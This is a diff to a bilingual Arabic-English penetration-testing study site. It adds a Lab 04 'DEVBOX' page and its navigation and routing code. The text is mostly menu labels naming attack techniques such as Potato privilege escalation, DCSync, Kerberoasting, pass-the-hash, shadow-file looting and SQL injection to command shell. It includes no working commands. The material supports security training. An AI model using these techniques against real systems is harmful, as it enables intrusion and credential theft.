+<li data-i18n="lab04.str4" data-i18n-html="1">سألت «كيف دخّلت nfs؟» قبل ما تجاوب — فهم للأساس قبل الحفظ.</li>
+<li data-i18n="lab04.str5" data-i18n-html="1">رفع الصلاحيات <code class="lab-pill">4/4</code>: <code class="lab-pill">GTFOBins</code> لـ <code class="lab-pill">find</code>، واستبعدت <code class="lab-pill">Potato</code> و<code class="lab-pill">ntds.dit</code>.</li>
+<li data-i18n="lab04.str6" data-i18n-html="1">جمع المعلومات <code class="lab-pill">4/4</code>: <code class="lab-pill">shadow</code>، يوزرات، <code class="lab-pill">history</code>، ورفضت أدوات ويندوز.</li>
+</ul>
+</div>
+</article>
+
 <article class="lab-page" id="lab08">
 <a class="lab-back" href="#labs" data-i18n="labs.back">→ كل اللابات</a>
 <header class="lab-hero">
@@ -10064,7 +10296,7 @@ type C:\Users\Administrator\Desktop\proof.txt</code></pre></div>
     en:[["sc-s1","Scenario 1 · Credential Guard"],["sc-s1-q1","Q1 · SeImpersonate tool"],["sc-s1-q2","Q2 · After SYSTEM"],["sc-s1-q3","Q3 · Backup.kdbx"],["sc-s2","Scenario 2 · Server 2019"],["sc-s2-q1","Q1 · Which Potato?"],["sc-s2-q2","Q2 · Unquoted path"],["sc-s2-q3","Q3 · AlwaysInstallElevated"],["sc-s3","Scenario 3 · Pivot → SeBackup → DC"],["sc-s3-q1","Q1 · ligolo vs proxychains"],["sc-s3-q2","Q2 · SeBackup → SAM"],["sc-s3-q3","Q3 · ntds.dit / VSS"],["sc-s4","Scenario 4 · web shell → user"],["sc-s4-q1","Q1 · First enumeration"],["sc-s4-q2","Q2 · Where to try the password"],["sc-s4-q3","Q3 · After su"],["sc-s5","Scenario 5 · writable-dir cron"],["sc-s5-q1","Q1 · File vs directory"],["sc-s5-q2","Q2 · Replace the script"],["sc-s5-q3","Q3 · Why pspy"],["sc-s6","Scenario 6 · SUID, sudo & capabilities"],["sc-s6-q1","Q1 · Fastest path to root"],["sc-s6-q2","Q2 · SUID rule and -p"],["sc-s6-q3","Q3 · nmap NSE"],["sc-s6-q4","Q4 · sudo cleanup.py"],["sc-s6-q5","Q5 · Kernel exploit"],["sc-s6-q6","Q6 · LSM blocks GTFOBins"],["sc-s7","Scenario 7 · Writable /etc/passwd"],["sc-s7-q1","Q1 · Why instant root"],["sc-s7-q2","Q2 · Generate the hash"],["sc-s7-q3","Q3 · passwd vs shadow"],["sc-s8","Scenario 8 · NTLM / Net-NTLMv2 / CredGuard"],["sc-s8-q1","Q1 · Crack or PtH?"],["sc-s8-q2","Q2 · UAC remote / RID 500"],["sc-s8-q3","Q3 · psexec vs wmiexec"],["sc-s8-q4","Q4 · Crack or relay?"],["sc-s8-q5","Q5 · memssp under CredGuard"],["sc-s9","Scenario 9 · Tunnel golden conditions"],["sc-s9-q1","Q1 · -L or -R?"],["sc-s9-q2","Q2 · Remote or remote dynamic?"],["sc-s9-q3","Q3 · Hop to FILES03"],["sc-s9-q4","Q4 · Netsh or Plink?"],["sc-s9-q5","Q5 · Golden-conditions table"],["sc-s10","Scenario 10 · Ligolo pivot"],["sc-s10-q1","Q1 · -L or Ligolo?"],["sc-s10-q2","Q2 · Scan the subnet"],["sc-s10-q3","Q3 · FILES03 and sshuttle"],["sc-s10-q4","Q4 · JUMP04"],["sc-s10-q5","Q5 · Match conditions"],["sc-s11","Scenario 11 · AD enum"],["sc-s11-q1","Q1 · Empty Get-NetSession"],["sc-s11-q2","Q2 · GenericAll on group"],["sc-s11-q3","Q3 · cpassword / GPP"],["sc-s11-q4","Q4 · SharpHound Loop"],["sc-s11-q5","Q5 · Owned empty"],["sc-s11-q6","Q6 · Confirm AdminTo"],["sc-s11-q7","Q7 · Nested groups"],["sc-s12", "Scenario 12 · Lateral technique choice"],["sc-s12-q1", "Q1 · FILES04: PsExec or WinRM?"],["sc-s12-q2", "Q2 · WEB04 and WinRM"],["sc-s12-q3", "Q3 · PtH or crack?"],["sc-s12-q4", "Q4 · RPC 135 only"],["sc-s13", "Scenario 13 · Overpass and Pass the Ticket"],["sc-s13-q1", "Q1 · PtH or Overpass?"],["sc-s13-q2", "Q2 · whoami after Overpass"],["sc-s13-q3", "Q3 · TGT or TGS?"],["sc-s14", "Scenario 14 · Golden Ticket and Shadow"],["sc-s14-q1", "Q1 · Silver or Golden?"],["sc-s14-q2", "Q2 · Existing name and hostname"],["sc-s14-q3", "Q3 · Shadow or DCSync?"],["sc-s15", "Scenario 15 · Spray and AS-REP"],["sc-s15-q1", "Q1 · Lockout before spray"],["sc-s15-q2", "Q2 · AS-REP and hashcat 18200"],["sc-s15-q3", "Q3 · Re-clear Pre-Auth"],["sc-s16", "Scenario 16 · Kerberoasting and Silver"],["sc-s16-q1", "Q1 · User account and 13100"],["sc-s16-q2", "Q2 · Remove planted SPN"],["sc-s16-q3", "Q3 · Silver not Golden"],["sc-s17", "Scenario 17 · DCSync and cached creds"],["sc-s17-q1", "Q1 · DCSync and rights"],["sc-s17-q2", "Q2 · After hashes: move, don't crack"],["sc-s17-q3", "Q3 · LSASS needs local admin"],["sc-s18", "Scenario 18 · Spot SQLi and pick a path"],["sc-s18-q1", "Q1 · Login: bypass before UNION?"],["sc-s18-q2", "Q2 · ORDER BY and UNION rules"],["sc-s18-q3", "Q3 · Boolean or time-based?"],["sc-s18-q4", "Q4 · SELECT * inside IN"],["sc-s19", "Scenario 19 · UNION and information_schema"],["sc-s19-q1", "Q1 · Where to put version()?"],["sc-s19-q2", "Q2 · information_schema order"],["sc-s19-q3", "Q3 · Hashes or OUTFILE?"],["sc-s20", "Scenario 20 · RCE and sqlmap"],["sc-s20-q1", "Q1 · Enable xp_cmdshell"],["sc-s20-q2", "Q2 · INTO OUTFILE and the error"],["sc-s20-q3", "Q3 · --dump or --os-shell?"],["sc-s20-q4", "Q4 · Blind: no os-shell first"]]
   };
 
-  var LABS_SUBS_I18N={"ar": [["labs", "كل اللابات"], ["lab01", "لاب 01 · SRV01"], ["lab01-chain", "ملخص المسار"], ["lab01-recon", "1 · الاستطلاع"], ["lab01-guest", "شير guest"], ["lab01-access", "2 · الدخول الأولي"], ["lab01-priv", "3 · رفع الصلاحية"], ["lab01-pth", "4 · Pass the Hash"], ["lab01-review", "نقاط الانتباه"], ["lab02", "لاب 02 · DC01"], ["lab02-chain", "ملخص المسار"], ["lab02-recon", "1 · بدون كريدنشال"], ["lab02-enum", "تعداد"], ["lab02-asrep", "AS-REP"], ["lab02-users", "تحقق اليوزر"], ["lab02-domain", "2 · بعد m.ali"], ["lab02-kerb", "Kerberoast"], ["lab02-bloodhound", "BloodHound"], ["lab02-dcsync", "3 · DCSync"], ["lab02-pth", "4 · PtH"], ["lab02-review", "نقاط الانتباه"], ["lab03", "لاب 03 · WEB01"], ["lab03-chain", "ملخص المسار"], ["lab03-parallel", "مسار موازي"], ["lab03-recon", "1 · الاستطلاع"], ["lab03-enum", "2 · التعداد"], ["lab03-tomcat", "3 · Tomcat"], ["lab03-deploy", "نشر .war"], ["lab03-priv", "4 · PrivEsc"], ["lab03-potato", "GodPotato"], ["lab03-final", "الدخول النهائي"], ["lab03-review", "نقاط الانتباه"], ["lab08", "لاب 08 · fabric.local"], ["lab08-scope", "الشبكة"], ["lab08-chain", "ملخص المسار"], ["lab08-esc1", "وش هو ESC1"], ["lab08-s1", "01 · find"], ["lab08-s2", "02 · req"], ["lab08-s3", "03 · auth"], ["lab08-s4", "04 · DC"], ["lab08-wrong", "منعطفات خاطئة"], ["lab09", "لاب 09 · titan.local"], ["lab09-scope", "الشبكة"], ["lab09-chain", "ملخص المسار"], ["lab09-acl-bg", "ACL Abuse"], ["lab09-s1", "01 · BloodHound"], ["lab09-s2", "02 · Shadow"], ["lab09-ref", "مرجع GenericWrite"], ["lab09-s3", "03 · WriteDacl"], ["lab09-s4", "04 · DCSync"], ["lab09-wrong", "منعطفات خاطئة"], ["lab14", "لاب 14 · SRV-WEB01"], ["lab14-scope", "الشبكة"], ["lab14-chain", "ملخص المسار"], ["lab14-bg", "SeImpersonate"], ["lab14-s0", "00 · تأكيد"], ["lab14-s1", "01 · بصمة OS"], ["lab14-s2", "02 · اختيار Potato"], ["lab14-s3", "03 · شل SYSTEM"], ["lab14-god", "GodPotato"], ["lab14-s4", "04 · proof"], ["lab14-exam", "جدول Potato"], ["lab14-review", "انتبه"]], "en": [["labs", "All labs"], ["lab01", "Lab 01 · SRV01"], ["lab01-chain", "Attack chain"], ["lab01-recon", "1 · Recon"], ["lab01-guest", "guest share"], ["lab01-access", "2 · Initial access"], ["lab01-priv", "3 · Privilege escalation"], ["lab01-pth", "4 · Pass the Hash"], ["lab01-review", "Watch-outs"], ["lab02", "Lab 02 · DC01"], ["lab02-chain", "Attack chain"], ["lab02-recon", "1 · No creds"], ["lab02-enum", "Enumeration"], ["lab02-asrep", "AS-REP"], ["lab02-users", "User verify"], ["lab02-domain", "2 · After m.ali"], ["lab02-kerb", "Kerberoast"], ["lab02-bloodhound", "BloodHound"], ["lab02-dcsync", "3 · DCSync"], ["lab02-pth", "4 · PtH"], ["lab02-review", "Watch-outs"], ["lab03", "Lab 03 · WEB01"], ["lab03-chain", "Attack chain"], ["lab03-parallel", "Parallel path"], ["lab03-recon", "1 · Recon"], ["lab03-enum", "2 · Enumeration"], ["lab03-tomcat", "3 · Tomcat"], ["lab03-deploy", ".war deploy"], ["lab03-priv", "4 · PrivEsc"], ["lab03-potato", "GodPotato"], ["lab03-final", "Final access"], ["lab03-review", "Watch-outs"], ["lab08", "Lab 08 · fabric.local"], ["lab08-scope", "Scope"], ["lab08-chain", "Attack chain"], ["lab08-esc1", "What is ESC1"], ["lab08-s1", "01 · find"], ["lab08-s2", "02 · req"], ["lab08-s3", "03 · auth"], ["lab08-s4", "04 · DC"], ["lab08-wrong", "Wrong turns"], ["lab09", "Lab 09 · titan.local"], ["lab09-scope", "Scope"], ["lab09-chain", "Attack chain"], ["lab09-acl-bg", "ACL abuse"], ["lab09-s1", "01 · BloodHound"], ["lab09-s2", "02 · Shadow"], ["lab09-ref", "GenericWrite ref"], ["lab09-s3", "03 · WriteDacl"], ["lab09-s4", "04 · DCSync"], ["lab09-wrong", "Wrong turns"], ["lab14", "Lab 14 · SRV-WEB01"], ["lab14-scope", "Scope"], ["lab14-chain", "Attack chain"], ["lab14-bg", "SeImpersonate"], ["lab14-s0", "00 · Confirm"], ["lab14-s1", "01 · OS fingerprint"], ["lab14-s2", "02 · Pick Potato"], ["lab14-s3", "03 · SYSTEM shell"], ["lab14-god", "GodPotato"], ["lab14-s4", "04 · Proof"], ["lab14-exam", "Potato cheat sheet"], ["lab14-review", "Watch next"]]};
+  var LABS_SUBS_I18N={"ar": [["labs", "كل اللابات"], ["lab01", "لاب 01 · SRV01"], ["lab01-chain", "ملخص المسار"], ["lab01-recon", "1 · الاستطلاع"], ["lab01-guest", "شير guest"], ["lab01-access", "2 · الدخول الأولي"], ["lab01-priv", "3 · رفع الصلاحية"], ["lab01-pth", "4 · Pass the Hash"], ["lab01-review", "نقاط الانتباه"], ["lab02", "لاب 02 · DC01"], ["lab02-chain", "ملخص المسار"], ["lab02-recon", "1 · بدون كريدنشال"], ["lab02-enum", "تعداد"], ["lab02-asrep", "AS-REP"], ["lab02-users", "تحقق اليوزر"], ["lab02-domain", "2 · بعد m.ali"], ["lab02-kerb", "Kerberoast"], ["lab02-bloodhound", "BloodHound"], ["lab02-dcsync", "3 · DCSync"], ["lab02-pth", "4 · PtH"], ["lab02-review", "نقاط الانتباه"], ["lab03", "لاب 03 · WEB01"], ["lab03-chain", "ملخص المسار"], ["lab03-parallel", "مسار موازي"], ["lab03-recon", "1 · الاستطلاع"], ["lab03-enum", "2 · التعداد"], ["lab03-tomcat", "3 · Tomcat"], ["lab03-deploy", "نشر .war"], ["lab03-priv", "4 · PrivEsc"], ["lab03-potato", "GodPotato"], ["lab03-final", "الدخول النهائي"], ["lab03-review", "نقاط الانتباه"], ["lab08", "لاب 08 · fabric.local"], ["lab08-scope", "الشبكة"], ["lab08-chain", "ملخص المسار"], ["lab08-esc1", "وش هو ESC1"], ["lab08-s1", "01 · find"], ["lab08-s2", "02 · req"], ["lab08-s3", "03 · auth"], ["lab08-s4", "04 · DC"], ["lab08-wrong", "منعطفات خاطئة"], ["lab09", "لاب 09 · titan.local"], ["lab09-scope", "الشبكة"], ["lab09-chain", "ملخص المسار"], ["lab09-acl-bg", "ACL Abuse"], ["lab09-s1", "01 · BloodHound"], ["lab09-s2", "02 · Shadow"], ["lab09-ref", "مرجع GenericWrite"], ["lab09-s3", "03 · WriteDacl"], ["lab09-s4", "04 · DCSync"], ["lab09-wrong", "منعطفات خاطئة"], ["lab14", "لاب 14 · SRV-WEB01"], ["lab14-scope", "الشبكة"], ["lab14-chain", "ملخص المسار"], ["lab14-bg", "SeImpersonate"], ["lab14-s0", "00 · تأكيد"], ["lab14-s1", "01 · بصمة OS"], ["lab14-s2", "02 · اختيار Potato"], ["lab14-s3", "03 · شل SYSTEM"], ["lab14-god", "GodPotato"], ["lab14-s4", "04 · proof"], ["lab14-exam", "جدول Potato"], ["lab14-review", "انتبه"], ["lab04", "لاب 04 · DEVBOX"], ["lab04-scope", "الشبكة"], ["lab04-chain", "ملخص المسار"], ["lab04-s1", "1 · nmap"], ["lab04-eval1", "تقييم 1"], ["lab04-s2", "2 · تعداد"], ["lab04-nfs-mount", "NFS mount"], ["lab04-nfs-bg", "NFS شرح"], ["lab04-eval2", "تقييم 2"], ["lab04-imp1", "تحسين NFS"], ["lab04-s3", "4 · SSH"], ["lab04-s4", "5 · root"], ["lab04-eval3", "تقييم 3"], ["lab04-find", "sudo find"], ["lab04-s5", "6 · Loot"], ["lab04-eval4", "تقييم 4"], ["lab04-summary", "ملخص"], ["lab04-review", "نقاط قوة"]], "en": [["labs", "All labs"], ["lab01", "Lab 01 · SRV01"], ["lab01-chain", "Attack chain"], ["lab01-recon", "1 · Recon"], ["lab01-guest", "guest share"], ["lab01-access", "2 · Initial access"], ["lab01-priv", "3 · Privilege escalation"], ["lab01-pth", "4 · Pass the Hash"], ["lab01-review", "Watch-outs"], ["lab02", "Lab 02 · DC01"], ["lab02-chain", "Attack chain"], ["lab02-recon", "1 · No creds"], ["lab02-enum", "Enumeration"], ["lab02-asrep", "AS-REP"], ["lab02-users", "User verify"], ["lab02-domain", "2 · After m.ali"], ["lab02-kerb", "Kerberoast"], ["lab02-bloodhound", "BloodHound"], ["lab02-dcsync", "3 · DCSync"], ["lab02-pth", "4 · PtH"], ["lab02-review", "Watch-outs"], ["lab03", "Lab 03 · WEB01"], ["lab03-chain", "Attack chain"], ["lab03-parallel", "Parallel path"], ["lab03-recon", "1 · Recon"], ["lab03-enum", "2 · Enumeration"], ["lab03-tomcat", "3 · Tomcat"], ["lab03-deploy", ".war deploy"], ["lab03-priv", "4 · PrivEsc"], ["lab03-potato", "GodPotato"], ["lab03-final", "Final access"], ["lab03-review", "Watch-outs"], ["lab08", "Lab 08 · fabric.local"], ["lab08-scope", "Scope"], ["lab08-chain", "Attack chain"], ["lab08-esc1", "What is ESC1"], ["lab08-s1", "01 · find"], ["lab08-s2", "02 · req"], ["lab08-s3", "03 · auth"], ["lab08-s4", "04 · DC"], ["lab08-wrong", "Wrong turns"], ["lab09", "Lab 09 · titan.local"], ["lab09-scope", "Scope"], ["lab09-chain", "Attack chain"], ["lab09-acl-bg", "ACL abuse"], ["lab09-s1", "01 · BloodHound"], ["lab09-s2", "02 · Shadow"], ["lab09-ref", "GenericWrite ref"], ["lab09-s3", "03 · WriteDacl"], ["lab09-s4", "04 · DCSync"], ["lab09-wrong", "Wrong turns"], ["lab14", "Lab 14 · SRV-WEB01"], ["lab14-scope", "Scope"], ["lab14-chain", "Attack chain"], ["lab14-bg", "SeImpersonate"], ["lab14-s0", "00 · Confirm"], ["lab14-s1", "01 · OS fingerprint"], ["lab14-s2", "02 · Pick Potato"], ["lab14-s3", "03 · SYSTEM shell"], ["lab14-god", "GodPotato"], ["lab14-s4", "04 · Proof"], ["lab14-exam", "Potato cheat sheet"], ["lab14-review", "Watch next"], ["lab04", "Lab 04 · DEVBOX"], ["lab04-scope", "Scope"], ["lab04-chain", "Attack chain"], ["lab04-s1", "1 · nmap"], ["lab04-eval1", "Eval 1"], ["lab04-s2", "2 · Enum"], ["lab04-nfs-mount", "NFS mount"], ["lab04-nfs-bg", "NFS primer"], ["lab04-eval2", "Eval 2"], ["lab04-imp1", "NFS fix"], ["lab04-s3", "4 · SSH"], ["lab04-s4", "5 · root"], ["lab04-eval3", "Eval 3"], ["lab04-find", "sudo find"], ["lab04-s5", "6 · Loot"], ["lab04-eval4", "Eval 4"], ["lab04-summary", "Summary"], ["lab04-review", "Strengths"]]};
   var SUMMARIES_SUBS_I18N={
     ar:[["sum-m10","ملخص 10 · حقن SQL"],["sum-m10-concepts","مفاهيم"],["sum-m10-gold","شروط ذهبية"],["sum-m10-mind","تفكير اللاب"],["sum-m10-cmds","أوامر مختارة"],["sum-m10-traps","فخوخ"],["sum-m10-links","روابط"],["sum-m16","ملخص 16 · هجمات الباسورد"],["sum-m16-concepts","مفاهيم"],["sum-m16-gold","شروط ذهبية"],["sum-m16-mind","تفكير اللاب"],["sum-m16-cmds","أوامر مختارة"],["sum-m16-traps","فخوخ"],["sum-m16-links","روابط"],["sum-m17","ملخص 17 · تصعيد ويندوز"],["sum-m17-concepts","مفاهيم"],["sum-m17-gold","شروط ذهبية"],["sum-m17-mind","تفكير اللاب"],["sum-m17-cmds","أوامر مختارة"],["sum-m17-traps","فخوخ"],["sum-m17-links","روابط"],["sum-m18","ملخص 18 · تصعيد لينكس"],["sum-m18-concepts","مفاهيم"],["sum-m18-gold","شروط ذهبية"],["sum-m18-mind","تفكير اللاب"],["sum-m18-cmds","أوامر مختارة"],["sum-m18-traps","فخوخ"],["sum-m18-links","روابط"],["sum-m19","ملخص 19 · تحويل المنافذ"],["sum-m19-concepts","مفاهيم"],["sum-m19-gold","شروط ذهبية"],["sum-m19-mind","تفكير اللاب"],["sum-m19-cmds","أوامر مختارة"],["sum-m19-traps","فخوخ"],["sum-m19-links","روابط"],["sum-m21","ملخص 21 · Metasploit"],["sum-m21-concepts","مفاهيم"],["sum-m21-gold","شروط ذهبية"],["sum-m21-mind","تفكير اللاب"],["sum-m21-cmds","أوامر مختارة"],["sum-m21-traps","فخوخ"],["sum-m21-links","روابط"],["sum-m22","ملخص 22 · تعداد AD"],["sum-m22-concepts","مفاهيم"],["sum-m22-gold","شروط ذهبية"],["sum-m22-mind","تفكير اللاب"],["sum-m22-cmds","أوامر مختارة"],["sum-m22-traps","فخوخ"],["sum-m22-links","روابط"],["sum-m23","ملخص 23 · مصادقة AD"],["sum-m23-concepts","مفاهيم"],["sum-m23-gold","شروط ذهبية"],["sum-m23-mind","تفكير اللاب"],["sum-m23-cmds","أوامر مختارة"],["sum-m23-traps","فخوخ"],["sum-m23-links","روابط"],["sum-m24","ملخص 24 · الحركة الجانبية"],["sum-m24-concepts","مفاهيم"],["sum-m24-gold","شروط ذهبية"],["sum-m24-mind","تفكير اللاب"],["sum-m24-cmds","أوامر مختارة"],["sum-m24-traps","فخوخ"],["sum-m24-links","روابط"]],
     en:[["sum-m10","Summary 10 · SQLi"],["sum-m10-concepts","Concepts"],["sum-m10-gold","Golden conditions"],["sum-m10-mind","Lab mindset"],["sum-m10-cmds","Key commands"],["sum-m10-traps","Traps"],["sum-m10-links","Links"],["sum-m16","Summary 16 · Password attacks"],["sum-m16-concepts","Concepts"],["sum-m16-gold","Golden conditions"],["sum-m16-mind","Lab mindset"],["sum-m16-cmds","Key commands"],["sum-m16-traps","Traps"],["sum-m16-links","Links"],["sum-m17","Summary 17 · Windows PrivEsc"],["sum-m17-concepts","Concepts"],["sum-m17-gold","Golden conditions"],["sum-m17-mind","Lab mindset"],["sum-m17-cmds","Key commands"],["sum-m17-traps","Traps"],["sum-m17-links","Links"],["sum-m18","Summary 18 · Linux PrivEsc"],["sum-m18-concepts","Concepts"],["sum-m18-gold","Golden conditions"],["sum-m18-mind","Lab mindset"],["sum-m18-cmds","Key commands"],["sum-m18-traps","Traps"],["sum-m18-links","Links"],["sum-m19","Summary 19 · Port redirection"],["sum-m19-concepts","Concepts"],["sum-m19-gold","Golden conditions"],["sum-m19-mind","Lab mindset"],["sum-m19-cmds","Key commands"],["sum-m19-traps","Traps"],["sum-m19-links","Links"],["sum-m21","Summary 21 · Metasploit"],["sum-m21-concepts","Concepts"],["sum-m21-gold","Golden conditions"],["sum-m21-mind","Lab mindset"],["sum-m21-cmds","Key commands"],["sum-m21-traps","Traps"],["sum-m21-links","Links"],["sum-m22","Summary 22 · AD enum"],["sum-m22-concepts","Concepts"],["sum-m22-gold","Golden conditions"],["sum-m22-mind","Lab mindset"],["sum-m22-cmds","Key commands"],["sum-m22-traps","Traps"],["sum-m22-links","Links"],["sum-m23","Summary 23 · AD auth"],["sum-m23-concepts","Concepts"],["sum-m23-gold","Golden conditions"],["sum-m23-mind","Lab mindset"],["sum-m23-cmds","Key commands"],["sum-m23-traps","Traps"],["sum-m23-links","Links"],["sum-m24","Summary 24 · Lateral movement"],["sum-m24-concepts","Concepts"],["sum-m24-gold","Golden conditions"],["sum-m24-mind","Lab mindset"],["sum-m24-cmds","Key commands"],["sum-m24-traps","Traps"],["sum-m24-links","Links"]]
@@ -10325,6 +10557,7 @@ var MODULES=[
     if(h==='lab01' || h.indexOf('lab01-')===0) return 'lab01';
     if(h==='lab02' || h.indexOf('lab02-')===0) return 'lab02';
     if(h==='lab03' || h.indexOf('lab03-')===0) return 'lab03';
+    if(h==='lab04' || h.indexOf('lab04-')===0) return 'lab04';
     if(h==='lab08' || h.indexOf('lab08-')===0) return 'lab08';
     if(h==='lab09' || h.indexOf('lab09-')===0) return 'lab09';
     if(h==='lab14' || h.indexOf('lab14-')===0) return 'lab14';
@@ -10434,7 +10667,7 @@ var MODULES=[
   function isValidRouteHash(h){
     if(!h) return false;
     if(h==='cards') return !!document.getElementById('cards');
-    if(h==='labs' || h==='lab01' || h==='lab02' || h==='lab03' || h==='lab08' || h==='lab09' || h==='lab14' || (h && (h.indexOf('lab01-')===0 || h.indexOf('lab02-')===0 || h.indexOf('lab03-')===0 || h.indexOf('lab08-')===0 || h.indexOf('lab09-')===0 || h.indexOf('lab14-')===0))){
+    if(h==='labs' || h==='lab01' || h==='lab02' || h==='lab03' || h==='lab04' || h==='lab08' || h==='lab09' || h==='lab14' || (h && (h.indexOf('lab01-')===0 || h.indexOf('lab02-')===0 || h.indexOf('lab03-')===0 || h.indexOf('lab04-')===0 || h.indexOf('lab08-')===0 || h.indexOf('lab09-')===0 || h.indexOf('lab14-')===0))){
       if(h==='labs') return !!document.getElementById('labs');
       var root=labPageId(h);
       return !!document.getElementById(h) || (root && !!document.getElementById(root));
